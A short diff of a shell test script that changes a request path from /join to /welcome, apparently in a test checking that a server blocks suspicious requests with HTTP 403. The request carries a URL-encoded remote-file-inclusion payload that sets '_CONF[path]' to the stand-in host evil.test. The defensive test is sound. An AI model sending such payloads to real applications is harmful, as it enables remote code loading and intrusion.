@@ -207,7 +207,7 @@ leaks() {
   [ "$code" = 403 ] || fail "get W1${run_id}" "$code" "body"
   markers="${markers} W1${run_id}"
 
-  code=$(get "/join?invite=${qtoken}&probe=W2${run_id}&q=_CONF%5Bpath%5D%3Dhttp%3A%2F%2Fevil.test")
+  code=$(get "/welcome?invite=${qtoken}&probe=W2${run_id}&q=_CONF%5Bpath%5D%3Dhttp%3A%2F%2Fevil.test")
   [ "$code" = 403 ] || fail "get W2${run_id}" "$code" "body"
   markers="${markers} W2${run_id}"
 
